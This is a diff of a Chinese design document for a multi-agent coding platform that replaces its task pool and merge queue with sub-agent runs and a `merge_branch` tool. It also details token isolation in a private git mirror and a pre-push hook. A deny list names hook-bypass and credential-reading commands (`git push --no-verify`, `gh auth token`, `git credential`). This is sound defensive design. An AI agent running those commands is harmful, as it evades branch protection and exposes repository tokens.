+- **任务结束自动关卡片**（历史，任务机制已在 #119 删除）：子代理 run 有未答的阻塞卡片时算等待中、不交付（[subagents.md](subagents.md) §4 第 3 点），run 终态时是否自动关卡片待块 2 实现后核对。旧写法：任务 done / failed / cancelled 时（`TaskFinished` 钩子），这个任务（`at_questions.task_id`）还开着的卡片自动关闭：提问卡片状态 `cancelled`、答案“任务已结束，卡片自动关闭”、`decided_by = task:ended`，成员还在等的 ask_user / ask_lead 调用带这句话返回；权限卡片按 deny 处理（`approvals.TaskEnded`），回合继续。`core.ThreadQuestionsWaiting` 也不再统计已结束任务的卡片，open_pr / finish / 合并循环不会被它们挡住（兼顾修复前遗留的卡片）。
 - **待办清单**：PreToolUse 看到 `TodoWrite` 时发 `session.event {kind: todos, todos[]}`。控制台只保留统筹和组长的（成员的太吵）：对话里每人一张 `kind = todos` 的消息卡，最新一张没全部完成就原地更新（`UPDATE at_messages`，同 id 的 `message` 事件，网页按 id 替换），全部完成后再来的清单开新卡。网页画成清单：完成的划掉，进行中的用转圈和 `activeForm`。
 - **计划**：`ExitPlanMode` 的计划在 SDK 0.3.325 里不在工具输入里，而是 CLI 写在配置目录 `plans/` 下的文件；守护进程在 PostToolUse 取 `tool_response.plan`，没有就读 `tool_response.filePath`（必须在 Claude 配置目录里），发 `session.event {kind: plan, plan}`，控制台存成 `kind = plan` 的消息卡（Markdown，长的折叠）。`ask` 岗位的 `ExitPlanMode` 走审批，卡片显示成“计划等你批准”（批准计划 / 提修改意见）。
 - **交付物**：`publish_file`、`publish_deliverable` 成功后在发布者的对话里加一张 `kind = artifact` 的消息卡（`meta.deliverable = {id, kind, title, url, hosted, entry, render, version}`），网页显示类型图标、标题、版本；托管文件打开查看器 `/projects/:pid/deliverables/:id`，链接类直接打开链接。
@@ -305,13 +307,13 @@ Codex 会话 ──(http://127.0.0.1:<port>/mcp/<sid>/<每次 ─┘            
 - **项目指令**：用户写的指令和规则（最多 16,000 字），存在 `at_projects.context`（API 字段名仍是 `context`，原来的“项目上下文 / 您想做些什么”就是它，数据不用迁移；通用分区不再显示它）。每个会话的 `systemPrompt.append` 都带 `## 项目指令（用户编写…必须遵守）`；各仓库的基准分支也写在这里（§8.1）。
 - **自动记忆**：员工自己记的笔记，按文件存在 `at_memory_files (project_id, name, description, content, updated_by, …)`。`MEMORY.md` 是索引：每个会话开始时注入（前 200 行、最多 12 KB，超出的部分提示用 `memory_read("MEMORY.md")` 读全文并精简），MEMORY.md 没链接到的文件另列 `其他记忆文件：name — description`。主题文件（`testing.md` 之类，名字可以是中文，`.md` 自动补上，最多 200 个，每个最多 32,000 字）按需用 `memory_read` 读。
   - 工具：`memory_list`、`memory_read(name)`（统筹、组长、成员）；`memory_write(name, description?, content)`、`memory_delete(name)`（统筹、组长）。写主题文件必须带一句描述，平台在 MEMORY.md 里维护它的 `- [name](name) — description` 一行（改写时替换、删除时去掉）；`name = MEMORY.md` 直接改写索引本身，MEMORY.md 不能删。`remember(text)` 是往 MEMORY.md 末尾追加 `- text` 的快捷方式。`updated_by` 记写入者（`coordinator`、`lead-1 · #3`、`user`、`platform`）。被拒的写入（名字、长度、数量、缺描述）以 `isError` 结果回给模型。
-  - 提示词里的使用说明：记用户偏好、决定和理由、项目约定（构建、测试、发布、分支）、踩过的坑、外部系统；不记任务进度、临时状态、看代码就知道的事和秘密；改之前先读，过时的改正或删除。成员被告知只读，值得记的写进 `complete_task` 总结由组长整理。
+  - 提示词里的使用说明：记用户偏好、决定和理由、项目约定（构建、测试、发布、分支）、踩过的坑、外部系统；不记任务进度、临时状态、看代码就知道的事和秘密；改之前先读，过时的改正或删除。成员被告知只读，子代理 run 值得记的写进 `report_result` 的 summary，由组长整理。
   - 组长 `finish(summary)` 的总结进 `thread-summaries.md`（§6.3）。
   - 网页：MEMORY.md 一行（作用范围、更新时间），记忆文件列表；点开是 Markdown 查看，可编辑、删除、新建（`PUT/DELETE /api/projects/{pid}/memory/{name}`），保存后新开的会话读到。项目首页的“项目记忆”框列出 MEMORY.md 和前几个文件。
   - 迁移 `00140_memory_files.sql`：`at_project_memory` 的用户 / 统筹笔记变成 MEMORY.md 的要点（置顶在前），`#<no>` / `thread:<no>` 来源的讨论串总结变成 `thread-summaries.md` 的各节；旧表删除（Down 把每个文件还原成一条笔记，MEMORY.md 置顶）。
 - **记忆在共享文件夹里（00500，2026-11-27 用户定）**：开了共享文件夹时记忆就是文件，项目的在 `projects/<pid>/.memory/`，**用户记忆**（这个用户所有项目共用的偏好和习惯）在 `shared/.memory/`，都是 MEMORY.md + 带 frontmatter（name、description、可选 type）的主题文件；文件是正本，表是缓存（`at_memory_files`、`at_user_memory_files`），平台写入先记 pending 再写进文件夹，节点上的修改由同步读回并记到动手的员工名下（`shared-folder.md`“Memory”）。统筹、组长、成员都用自己的文件工具直接改（统筹和只读组长通过 `claude.memory_files` 只放开 `.memory/` 两个目录）；用不了文件工具时用 `memory_*`（新增 `memory_edit` 局部替换，`scope: "user"` 改用户记忆）。每个会话（包括单人会话）的提示词带“## 用户记忆”，排在“## 项目记忆”前面；冲突时项目指令 > 项目记忆 > 用户记忆。网页：设置 → 我的记忆（`/api/me/memory`）。
 
-## 7. 讨论串、调度与任务池
+## 7. 讨论串与子代理
 
 ### 7.1 讨论串生命周期
 
@@ -320,45 +322,38 @@ queued ──开工──► running ◄──► waiting（有等你处理的�
    │               │
    │               ├──► review（open_pr 后） ──accept / 自动合并（§8.4）──► done ──► archived
    │               │                 └──reject / CI 失败──► running
-   │               ├──► paused（用户暂停：中断所有回合，会话 park，任务池停止派发）
+   │               ├──► paused（用户暂停：中断所有回合，会话 park，排队的 run 不再放行）
    └───────────────┴──► failed（组长报告失败或不可恢复错误）
 ```
 
 开工（`queued → running`）由 orchestrator 做。同一用户（跨项目）同时处于 `running` 或 `waiting` 的讨论串数（Admin 页“每人最多同时运行的讨论串”）可用 `max_running_threads` 限制（全局在 `at_settings.platform.max_running_threads`，默认 0 = 不限；`at_users.max_running_threads` 可单独覆盖，NULL = 用全局，0 = 不限），设了上限时超出的新串停在 `queued`，有串结束或暂停时按创建顺序开工；Thread 页对排队的串显示“排队中（前面还有 n 个）”。
 
 1. 分配编号与分支名 `thread/<no>-<slug>`；GitHub API 从基准分支建 ref（已存在跳过）。
-2. 按岗位模板实例化员工 `<role>-<n>`（写 `at_employees`），节点在岗位 `nodes` 里挑：每次开新会话在有空槽的在线节点里按负载分挑（该运行时的订阅用量——5 小时 / 每周 / 模型每周窗口——加上每个活跃会话 10 分，低者优先），会话在多个节点间分摊；额度紧张（5 小时窗口 ≥ 85% 或任一周窗口 ≥ 95%，用户可在节点页改）的节点只在别的节点也都紧张时才选，员工不绑定节点（`shared-members.md` §4.3）。
+2. 建组长 `lead-<no>`（写 `at_employees`）。组长和每个 run 开会话时，节点在岗位 `nodes` 里挑：每次开新会话在有空槽的在线节点里按负载分挑（该运行时的订阅用量——5 小时 / 每周 / 模型每周窗口——加上每个活跃会话 10 分，低者优先），会话在多个节点间分摊；额度紧张（5 小时窗口 ≥ 85% 或任一周窗口 ≥ 95%，用户可在节点页改）的节点只在别的节点也都紧张时才选，员工不绑定节点，run 只挑报告了 `agent_runs` 特性的节点（[subagents.md](subagents.md) §3）。
 3. 给组长发 `git.prepare`（worktree）+ `session.open`，第一条消息 = 统筹的 brief。
-4. 成员**懒启动**：任务池里有该岗位可领的任务时才开会话（省进程、省额度）。
+4. 成员没有常驻会话：组长 `spawn_agent` 时才为那个 run 开会话，run 结束就关。
 
 讨论串的“等你处理”数 = open 的 user 提问 + 待审批卡片 + （review 状态时）验收。
 
-### 7.2 两级任务
+### 7.2 计划和子代理
 
-- **主任务**（`at_main_tasks`）= 组长 `update_plan` 的步骤，带稳定 id；小任务通过 `main_task_id` 挂在下面。组长改计划时按标题匹配保留 id。
-- **小任务**（`at_tasks`）状态：`pending`（池中待领）→ `claimed` → `running` → `review`（等审查岗）→ `decision`（等决策岗，可选）→ `merging`（在合并队列里）→ `done`；以及 `failed`、`cancelled`、`blocked`（依赖未满足）。关卡开关在项目设置（交付流程）里，关掉的关卡直接跳过。
-- 主任务下全部小任务 `done` → 主任务自动 `done`（组长也可手动改）。
+- **主任务**（`at_main_tasks`）= 组长 `update_plan` 的步骤，带稳定 id，组长改计划时按标题匹配保留 id；组长自己打勾。
+- **子代理 run**（`at_agent_runs`，[subagents.md](subagents.md) §2）状态：`queued`（排队，不占名额）→ `starting` → `running`（回合结束但在等卡片、定时唤醒时仍是 running）→ `completed` / `failed` / `timed_out` / `cancelled`；会话中断时 `interrupted`，平台续接（三种 runtime 都由平台补发“继续”）或按原指令重开，自动重试最多 1 次。
+- 历史讨论串的小任务（`at_tasks`）、会议（`at_meetings` / `at_panels`）和合并队列（`at_merge_queue` 的旧条目）只读保留，讨论串详情里显示只读的旧任务列表。
 
-### 7.3 任务池调度
+### 7.3 子代理的调度
 
-任务进**项目级任务队列**，由项目的空闲成员领取（细节见 [shared-members.md](shared-members.md) §4）：
+细节见 [subagents.md](subagents.md) §4，这里只列规则：
 
-- 触发：任务新建 / 状态变化、成员回合结束且手里没任务、节点上线（节点主人有待领任务的项目）、定时（每 10 s 兜底）。触发写 Valkey 频道 `sched:<project>`，调度循环（advisory lock 选主）按项目消费。
-- 领取：可领取 = `pending`、依赖都满足（软依赖：上游已提交；硬依赖：上游 `done`；`ready_at` 非空）、讨论串 `running` / `waiting` / `review`、岗位匹配；空闲 = 全项目没有 claimed / running 任务。每一轮取空闲成员和最多 200 个可领取任务，纯函数 `pick`（`scheduler/score.go`）按档位挑最好的一对：点名 > 返工预留（审查打回、CI / 冲突修复留给原成员 5 分钟）> 饿死（可领取超过 5 分钟）> 依赖粘性 > 讨论串粘性 > 同仓库 > 其他；平台开的审查 / 决策任务在同岗位另有可领的同事时不给被审任务的作者，过了饿死时限才放给作者（最低档，见 shared-members.md §4.1）；锁住成员和任务再核对一次后改成 `claimed`。
-- 领取后发事件 `task.claimed`（办公室里那人“走到任务板 → 领取 → 回工位”就由它驱动），再给该成员 `session.send`（必要时先 `git.prepare` + `session.open`）。消息正文 = 任务说明 + 依赖任务的交接内容 + 工作目录同步结果 + 简报（名单、未读留言）。
-- **开工前同步**（shared-members.md §4.2）：员工已有节点、节点支持 `git_sync` 时，领取后先按仓库发 `git.prepare {sync}`（普通任务 `member` 模式同步到讨论串分支；审查 / 决策任务 `review` 模式检出被审的成员分支），任务停在 `claimed`（`sync_pending`），结果都回来才发任务简报；2 分钟没回来照发，并注明没同步。
-- **交接内容**：每个依赖任务给出做的人、总结（≤ 3000 字）、`complete_task` 的 `handoff`（有下游依赖时第一次不写会被提醒一次）、合并进讨论串分支的范围和改动文件（`at_merge_queue.base_sha` 到合并后的 sha，GitHub compare 取文件，记在 `at_tasks.merged`）和审查 / 决策结论。
-- **自动推送**：成员回合结束时手里的任务还在 running，平台把已提交的工作推到成员分支（每人 5 分钟最多一次，没有新提交节点不推），节点掉线也丢不了已提交的工作。
-- **完成判定**：成员调用 `complete_task` 才算完成；完成后按 §6.4 通知组长。若回合结束（`result`）而任务仍 running（且没有挂起的提问卡片、也没有绑定在该任务上且生效中的一次性定时唤醒），平台按累计未完成回合数升级处理：第 1 次推提醒“如果做完了请调用 complete_task；没做完请继续”，第 2 次再提醒并提示等待外部事件时用 `schedule_create` 设唤醒，累计第 3 次仍未完成 → 任务标 `blocked`（`nudges > 0`），给组长发 `[Task t7 · dev-1 · 需要关注]`；成员中途调用 `report_progress` 会把 `nudges` 清零。此类因回合结束被标 `blocked` 的任务，之后只要成员恢复活动（开始新回合、调用工具）或绑定的定时唤醒到点（共享成员若正在其他讨论串跑回合则顺延唤醒），就自动清零 `nudges` 并回到 `running`。这比 v1 “用最后一条 result 当输出”可靠，因为常驻会话里一个回合不等于一个任务。
-- **报错回合**（#115）：运行环境把回合报错结束（`is_error`、`result_subtype` 不是 `success`、或模型是 `<synthetic>`）不算“没交”，不计 `nudges`；`cancelled`/`interrupted` 和平台自己打断的回合（Claude 报 `error_during_execution`，orchestrator 记 2 分钟的“刚打断”标记）什么都不算。报错回合给组长发 `[Task t7 · dev-1 · 运行环境错误] 节点 … · 模型 …：原文`（同一会话同一错误只发一次），第 1 次给成员一条重试提醒，连续第 2 次把该节点的这个模型标为不可用 30 分钟（nodepick 软避让 `model_unavailable`）、关会话、按会话崩溃的路子把任务退回队列（计 attempt），并通知组长 `已退回队列`。正常结束的回合清掉连续计数。
-- 一个成员全项目同一时间只有一个 claimed / running 任务；`can_delegate` 的子任务也进同一个队列。领到别的讨论串的任务时先关掉旧会话（`switch_thread`），在新讨论串开会话。
-- **会话管理**（shared-members.md §5）：同一讨论串里领下一个任务时，按岗位的 `clear_after_tasks`（会话已收到的任务简报数 `tasks_done`）和 `compact_between_pct`（上次回合结束的 `context_used` 对 `context_limit` 的比例）决定继续、先压缩（`session.compact`，任务停在 `claimed`，`session.compacted` 或 10 分钟后再同步、发简报）还是 clear（`context_clear` 关会话，简报开新会话并带讨论串摘要）；节点没有 `session_compact` 时该压缩的改为 clear；会话正在跑回合时不动它。任务简报带“任务锚点”（`session.send.anchor`），任务中运行时自己压缩后守护进程把它补回去；同一任务任务中压缩 ≥ 2 次给组长发一次“考虑拆小”。
-- 讨论串结束：关掉在这个讨论串开着的会话（组长和在这里干活的成员），清空成员的 `current_thread_id`，按“在这里干过活的成员”删成员分支、清 checkout；成员本身不受影响。
-- 失败重试：`complete_task` 报失败或会话崩溃时任务回池（`attempt+1`，上限 2），超限 `failed` 并通知组长。
-- 依赖断了：任务 `failed` 或 `cancelled` 时，依赖它的 `pending` 任务（以及再依赖它们的）都标为 `blocked` 并给组长发一条 `[Task t3 · 失败了] 依赖它的 t5、t6 已标为 blocked…`：这些任务的依赖永远满足不了，不能悄悄留在池里。组长 `cancel_task` 后重新拆，或由用户在任务页重试。同理，`assign_task` 的 `depends_on` 里有 `failed` / `cancelled` 的任务时直接拒绝（错误写明依赖和状态），重试一个依赖仍是 `failed` / `cancelled` 的 blocked 任务也拒绝（409 `dependency_ended`，先重试那个依赖）。
-- 返工挡住下游：上游被审查打回（重新排队返工）时，还没领取的软依赖下游重新锁住，等上游再提交；打回通知里列出还在等它的下游任务（直接和间接）及其状态；组长可以用 `set_task_deps` 改掉不必等的依赖。平台开的审查 / 决策关任务不能改依赖。
+- **定义不占用**：`spawn_agent(agent)` 先按员工名找、再按岗位名找，把岗位快照（runtime、方案、模型、只读）冻结进 run；同一定义可以同时跑多个 run。
+- **并发和排队**：占名额的 run 数受两个上限：项目编制合计（`at_roles` 各成员岗位 count 之和）和单讨论串上限（项目设置 `agent_runs_per_thread`，默认 8）。超出就 `queued` 并写原因，不拒绝；控制面启动、run 进入终态、节点上线时按创建顺序放行（`Kick`），不轮询。开会话时没有可用节点也退回排队。
+- **首条消息**：组长的指令（必须自包含，run 看不到组长的对话）+ `inputs`（文件、交付物、其他 run 的结果和分支）+ 平台说明（你的分支、完成前跑本地检查、用 `report_result` 交付）。
+- **结果**：回合正常结束且没有在等（卡片、定时唤醒、可恢复的工具调用）时定稿：summary 取 `report_result`，没调就取最后一段回复；平台先推送 run 分支，再把结果、给组长的消息在同一事务落库，然后投递（§6.4）。组长不轮询，结果会叫醒它；`wait_agents` 在一组都有结果后给一条消息。
+- **超时和取消**：进入 `starting` 时按 `timeout_min` 排一个 River 定时任务，到点先提醒组长，再过 1/4 时长 `timed_out`；`cancel_agent` 和界面取消按 interrupt → close 的顺序关会话。讨论串结束时未结束的 run 一律取消，不投递结果。
+- **收尾**：有 run 排队或运行（或 merge_branch 还在等 CI）时 `finish` 不结束讨论串（`Runs.Blocker`，§8.4）。
+- **平台不审查**：没有审查关、决策关和依赖锁；要审查时组长起只读 run（`read_only = true`，base 写被审 run 的 handle），复杂的多份候选 / 会审由组长用 `group` 起多个 run 再合并（[workflows.md](workflows.md) 的并行步骤渲染成建议的 spawn 顺序）。
 
-## 8. 分支、worktree、合并队列、CI、PR
+## 8. 分支、worktree、merge_branch、CI、PR
 
 ### 8.1 目录和分支
 
@@ -368,40 +363,33 @@ queued ──开工──► running ◄──► waiting（有等你处理的�
 <root>/projects/<pid>/repos/<owner>__<repo>                    每个仓库一份共享克隆（只用来 fetch 和挂 worktree）
 <root>/projects/<pid>/coordinator                              空目录（统筹不检出任何仓库）
 <root>/projects/<pid>/threads/<no>/lead/<owner>__<repo>        每个仓库一个 worktree，分支 thread/<no>-<slug>（只读用）
-<root>/projects/<pid>/threads/<no>/<name>/<owner>__<repo>      每个仓库一个 worktree，分支 thread/<no>/<name>
+<root>/projects/<pid>/threads/<no>/agent/a<n>/<owner>__<repo>  子代理 run 的 worktree，分支 thread/<no>/agent/a<n>
+<root>/projects/<pid>/threads/<no>/<name>/<owner>__<repo>      历史：旧成员的 worktree，分支 thread/<no>/<name>
 ```
 
-- 会话的 cwd 是员工目录（`threads/<no>/<name>`），里面每个仓库一个子目录；提示词的“## 仓库”一节列出每个仓库的目录和本讨论串在该仓库的基准分支。多仓库之前开始的讨论串，worktree 直接在员工目录里（共享克隆在 `projects/<pid>/repo`）：项目仍只有一个仓库时继续沿用这个旧位置。
-- **讨论串分支按仓库懒创建**：开串时不建分支；某个仓库第一次有条目进合并队列时，平台才在该仓库从“本讨论串在该仓库的基准分支”建 `thread/<no>-<slug>`（`at_thread_repos.branch_created`）。基准分支 = 组长/统筹显式给的（`open_thread(repos=[{repo, base}])`、`assign_task(repo, base)`、`enqueue_merge(repo, base)`，记在 `at_thread_repos.base_branch`，分支建好后就固定），否则该仓库的默认分支。成员 worktree 从讨论串分支（已存在时）或该基准分支切出。
+- 会话的 cwd 是员工或 run 的目录（`threads/<no>/lead`、`threads/<no>/agent/a<n>`），里面每个仓库一个子目录；提示词的“## 仓库”一节列出每个仓库的目录和本讨论串在该仓库的基准分支。多仓库之前开始的讨论串，worktree 直接在员工目录里（共享克隆在 `projects/<pid>/repo`）：项目仍只有一个仓库时继续沿用这个旧位置。
+- **讨论串分支按仓库懒创建**：开串时不建分支；某个仓库第一次需要它时（run 从它切分支、`merge_branch` 合进来），平台才在该仓库从“本讨论串在该仓库的基准分支”建 `thread/<no>-<slug>`（`at_thread_repos.branch_created`）。基准分支 = 组长/统筹显式给的（`open_thread(repos=[{repo, base}])`、`spawn_agent(repos=[{repo, base}])`、`open_pr(repo, base)`，记在 `at_thread_repos.base_branch`，分支建好后就固定），否则该仓库的默认分支。run 的 worktree 从 `repos[].base`（默认讨论串分支；写成另一个 run 的 handle 时用那个 run 的分支）切出；只读 run 检出同名本地分支、从不推送（[subagents.md](subagents.md) §8）。
 - `git.prepare {mode: worktree|clone, repo, shared, cwd, branch, base}`：每个仓库一个作业，`session.open.prepare_jobs` 列出全部（`prepare` 为第一个，兼容旧守护进程），守护进程等它们全部成功再开会话。没有共享克隆就 clone；`git -C shared fetch origin --prune`；目标不是 worktree 就 `git -C shared worktree add -B <branch> <cwd> origin/<branch 已存在时> | origin/<base>`。clone 模式沿用 v1（每个仓库一份克隆）。
 - 每台节点上每个仓库一份共享克隆；同一节点上的 fetch / worktree 操作按共享克隆加文件锁（`.<dir>.agent-teams.lock`），避免并发 `worktree add` 打架。
-- **平台推送 + 员工自己推送**（§10.4）：成员调用 `push_branch()`（`complete_task` 前平台也会自动调用）→ 控制台给每个仓库发一个 `git.push {job_id, repo, cwd, refspec: "HEAD:refs/heads/thread/<no>/<name>", unchanged_against: [讨论串分支, 基准分支]}` 作业（同一次调用的作业共享 `meta.push_group`，全部回报后工具才返回）；HEAD 在这些分支之外没有提交的仓库，守护进程不推送，回 `unchanged: true`。推送过的仓库记在任务的 `at_tasks.pushed`（repo → sha） → 守护进程用**只为这一个作业**申请的令牌（只给本仓库、`contents: write`）执行 `git push --no-verify origin <固定 refspec>`。refspec 由控制台按员工身份生成，守护进程只接受 `refs/heads/thread/<no>/<employee>` 形式。讨论串分支只由控制台（合并队列，App 令牌）改动。
-  2026-11-17 起（用户：“用户会配置 gh 的，要把临时密钥让每个员工都能用上”）组长和成员的会话令牌也能推送分支、开 PR（§10.4），员工可以自己 `git push origin HEAD`、用 `gh`；平台的 `push_branch`/`complete_task` 推送、合并队列、`open_pr` 照旧。保护靠下面的 pre-push 钩子（加上 PreToolUse 的固定拒绝：`git push --no-verify`、`git -c core.hooksPath=…`、`gh auth token`、`git credential`）和建议的 GitHub 规则集。
+- **平台推送 + 员工自己推送**（§10.4）：run 调用 `push_branch()`（回合结束交付结果前平台也会自动推送）→ 控制台给每个仓库发一个 `git.push {job_id, repo, cwd, refspec: "HEAD:refs/heads/thread/<no>/agent/a<n>", unchanged_against: [讨论串分支, 基准分支]}` 作业（同一次调用的作业共享 `meta.push_group`，全部回报后工具才返回）；HEAD 在这些分支之外没有提交的仓库，守护进程不推送，回 `unchanged: true`。推送结果记进 run 的结果（`commits`）→ 守护进程用**只为这一个作业**申请的令牌（只给本仓库、`contents: write`）执行 `git push --no-verify origin <固定 refspec>`。refspec 由控制台按员工身份生成，守护进程只接受 `refs/heads/thread/<no>/<employee>` 和 `refs/heads/thread/<no>/agent/a<n>` 形式。讨论串分支只由控制台（`merge_branch`，App 令牌）改动。
+  2026-11-17 起（用户：“用户会配置 gh 的，要把临时密钥让每个员工都能用上”）组长和成员的会话令牌也能推送分支、开 PR（§10.4），员工可以自己 `git push origin HEAD`、用 `gh`；平台的 `push_branch` / 交付推送、`merge_branch`、`open_pr` 照旧。保护靠下面的 pre-push 钩子（加上 PreToolUse 的固定拒绝：`git push --no-verify`、`git -c core.hooksPath=…`、`gh auth token`、`git credential`）和建议的 GitHub 规则集。
 - **令牌只在守护进程自己的镜像里用**：共享克隆的 `.git` 员工可写（提交要落在那里），其中的 `remote.origin.url`、`url.*.insteadOf`、`http.proxy`、`core.fsmonitor`、过滤器等配置都不可信。所以守护进程为每个仓库在 `state/mirrors/<owner>__<repo>.git`（0700，员工不可读写）维护一个裸镜像：带令牌的 fetch 和 push 只在镜像里做（推送时先把 worktree 的 HEAD 取进镜像，再从镜像推固定 refspec 到固定 URL），共享克隆只从镜像本地 fetch，环境里没有令牌；守护进程在共享克隆和 worktree 里跑的所有 git 命令都用 `-c` 覆盖 `core.fsmonitor`、`core.hooksPath` 并清空已配置的过滤器驱动，环境里剔除 `AGENT_TEAMS_*`。
-- **pre-push 钩子**：守护进程把共享克隆及其所有 worktree 的 `core.hooksPath` 设为平台目录（员工不可写，§10.3）里的 `pre-push` 钩子。它拒绝：`AT_PROTECTED_REFS` 里的分支（控制台在 `session.open.env` 里给：讨论串分支、每个仓库本讨论串的基准分支和默认分支）、`main`/`master`/`origin/HEAD` 指向的分支（兜底）、不是自己当前分支的 `thread/*`（别的成员和讨论串的分支）、标签和任何非分支 ref；别的分支（自己的成员分支、新建的 `feature/*` 等）放行。提示里说明合并走合并队列（`enqueue_merge`/`open_pr`）和用户验收。钩子可被 `--no-verify` 或 `-c core.hooksPath` 绕过，PreToolUse 固定拒绝名单拦这两种写法，但员工手里确实有写令牌，所以 `ci/detect` 仍建议用户在仓库建规则集：保护基准分支和 `thread/*`（GitHub 规则集的 `*` 不跨 `/`，因此不覆盖 `thread/<no>/<name>` 成员分支），限制更新与强推，绕过者只设平台 App。
+- **pre-push 钩子**：守护进程把共享克隆及其所有 worktree 的 `core.hooksPath` 设为平台目录（员工不可写，§10.3）里的 `pre-push` 钩子。它拒绝：`AT_PROTECTED_REFS` 里的分支（控制台在 `session.open.env` 里给：讨论串分支、每个仓库本讨论串的基准分支和默认分支）、`main`/`master`/`origin/HEAD` 指向的分支（兜底）、不是自己当前分支的 `thread/*`（别的成员和讨论串的分支）、标签和任何非分支 ref；别的分支（自己的成员分支、新建的 `feature/*` 等）放行。提示里说明合并走 `merge_branch` / `open_pr` 和用户验收。钩子可被 `--no-verify` 或 `-c core.hooksPath` 绕过，PreToolUse 固定拒绝名单拦这两种写法，但员工手里确实有写令牌，所以 `ci/detect` 仍建议用户在仓库建规则集：保护基准分支和 `thread/*`（GitHub 规则集的 `*` 不跨 `/`，因此不覆盖 `thread/<no>/<name>` 成员分支），限制更新与强推，绕过者只设平台 App。
 - **workflow 文件**：员工和推送作业的写令牌都带 `workflows: write`（用户 2026-12-02 决定去掉“允许员工修改 workflow”开关：CI 配置也是员工要能修的代码），GitHub App 安装没授予该权限时令牌会被收窄。
 
-### 8.2 合并队列（成员分支 → 讨论串分支，全部在 GitHub 上做，不占节点）
+### 8.2 merge_branch（run 分支 → 讨论串分支，全部在 GitHub 上做，不占节点）
 
-每个讨论串一条队列（`at_merge_queue`），每个仓库一次处理一个条目（不同仓库的队头并行）：
+组长看过结果里的 checks 后调 `merge_branch(source, repos?, into?)`（[subagents.md](subagents.md) §6，`delivery/merge_branch.go`）：
 
-1. 条目进入（组长 `enqueue_merge`，或审查/决策关卡通过后自动进入）：任务推送过的每个仓库一个条目（`at_merge_queue.repo`；`enqueue_merge(repo)` 只合并其中一个）。没有任何改动的任务直接 `done`。任务状态 `merging`；任务在所有仓库都合并后才 `done`。该仓库还没有讨论串分支时先按 §8.1 创建。
-2. 建试合并分支：`mq/<no>/<entry_id>` = 讨论串分支当前 head（`POST /git/refs`），然后 `POST /repos/{o}/{r}/merges {base: mq/…, head: thread/<no>/<name>}`。
-   - 409 冲突 → 条目 `conflict`，给该成员生成修复任务“把 thread/<no>-<slug> rebase/merge 进你的分支并解决冲突”（`kind: fix`，直接点名该成员），任务回到 `running`。
-   - 非合并原因的失败（读讨论串分支、建试合并分支失败等，GitHub 5xx 除外，下一轮重试）→ 条目 `cancelled` 并通知组长；任务从 `merging` 回到 `blocked`（任务的其他仓库还在队列里时等它们走完；其他仓库合并完时也不记 done，而是 `blocked`），组长原因解决后可以再 `enqueue_merge(task_id)`。讨论串分支已记为建过（`branch_created`）但 GitHub 上读到 404（被删、或随已合并的 PR 删掉）时，先从基准分支重新切出再继续（合并队列关卡关掉时的直接合并同样处理），切不出来才按上面取消。重新切出时一定通知组长“讨论串分支 X 在仓库 R 上不存在，已从 B 重新切出”；该仓库的 PR 还没合并时，通知里列出此前合并进旧分支的任务（任务 id、成员、成员分支），说明改动可能不在新分支里：这些任务已是 done，不能再 `enqueue_merge`，要派新任务让成员确认成员分支上的提交后 complete_task 再入队。
-3. 等 CI（§8.3）在试合并分支 head 上的结果。
-4. 绿 → 快进讨论串分支：`PATCH /git/refs/heads/thread/<no>-<slug> {sha, force:false}`。如果讨论串 head 在此期间变了（422 非快进），回到第 2 步重建（最多 3 次）。
-5. 红 → 条目 `ci_failed`，按失败的 check 生成修复任务回池（`kind: fix`，role = 原任务岗位，优先该成员），附上失败 check 的名称、摘要和日志链接（Checks API `output.summary`）。
-6. 结束删除 `mq/*` 分支；任务 `done`；主任务打勾判断；发 `merge.*` 事件（机房的“合并队列”面板）。
-
-修复之后（#114 P12）：平台建的修复任务（`kind: fix`，`created_by: platform`）审查通过后自动入队；修复完成（合并了，或没有提交直接 done）后，被挡住的原任务自动重新入队（提交已在讨论串分支里的直接记 done），并通知组长；入队失败时原任务保持 `blocked` 并通知组长。防打转：原任务最近一个修复任务没有提交就完成（`merged` 为空）、原任务重新合并又失败（冲突或 CI 失败）时，不再自动派修复，原任务保持 `blocked`，通知组长接手。
-
-组长回合结束时的检查（#114，事件驱动，没有周期扫描）：讨论串没有任何东西在推进（没有进行中或可领取的任务、合并队列空、没有会话在回合中、没有有效的定时唤醒、待答卡片或限速等待）时，给组长发一次提醒，点名 blocked 的任务和审查已通过等 `enqueue_merge` 的任务、没做完的主任务、没开 PR 的合并；任务都结束了就改发收尾提醒。同一段停滞只发一次（`at_threads.stalled_note_at`，和守护进程重启后的检查共用）。不停滞时再看并行度（P1）：只有一个任务在动、同岗位有至少两个空闲成员、计划没做完，就提醒组长再拆（`parallel_note_key` 去重，任务 done 时也检查）。还没有任何任务的讨论串（组长在和用户对话）两种提醒都不发。
+1. `source` 是 run 的 handle（`a3` → `thread/<no>/agent/a3`）或任意分支；`into` 默认讨论串分支，也可以是收集分支（`panel/<no>/<name>`）。该仓库还没有讨论串分支时先按 §8.1 创建。
+2. 每个仓库建试合并分支 = 目标当前 head，再 `POST /repos/{o}/{r}/merges`。**任何一个仓库冲突，全部不动**，返回冲突文件和提示（让 run 把讨论串分支合进自己的分支解决，或起一个合并 run）。
+3. 没有阻塞的 CI 关卡（`ci.mode` 为 `off` / `background`）时立即快进目标分支；有关卡（`checks`）时同步返回 `{status: "ci_running", merge_id: "mgN"}`，复用 ciwatch 等试合并 head 的检查，绿了再快进，结果以 `[Merge mgN · merged]` / `[Merge mgN · ci_failed] …` 送达组长（先落库再投递，和结果事件同一通道）。
+4. 合并后删除远端 run 分支；每次合并在 `at_merge_queue` 记一行（`handle` = `mgN`，状态 merged / conflict / ci_failed）作审计。没有修复任务、没有重试循环：失败都交回组长决定。
 
 ### 8.3 CI（GitHub Checks）
 
 - 项目设置 `ci`: `{mode: off|checks|background, required: ["verify", "integration"], appear_timeout_s: 300, timeout_s: 3600}`。`required` 为空 = 所有 check 都要通过。
-- `mode`：`checks` 合并队列和 PR 都等检查通过（默认）；`off` 不读检查；`background` 后台兜底：合并队列不建试合并分支、直接合进讨论串分支，PR 也不因检查挡住收尾和合并，检查照常记录（`at_ci_runs`、`ci` 事件）。合并留下的讨论串分支头和已合并 PR 的合并提交记在 `at_ci_watch`，合并循环读到结论为止；失败时每个提交只通知一次：讨论串进行中通知组长，讨论串已结束或是 PR 的合并提交则通知统筹。
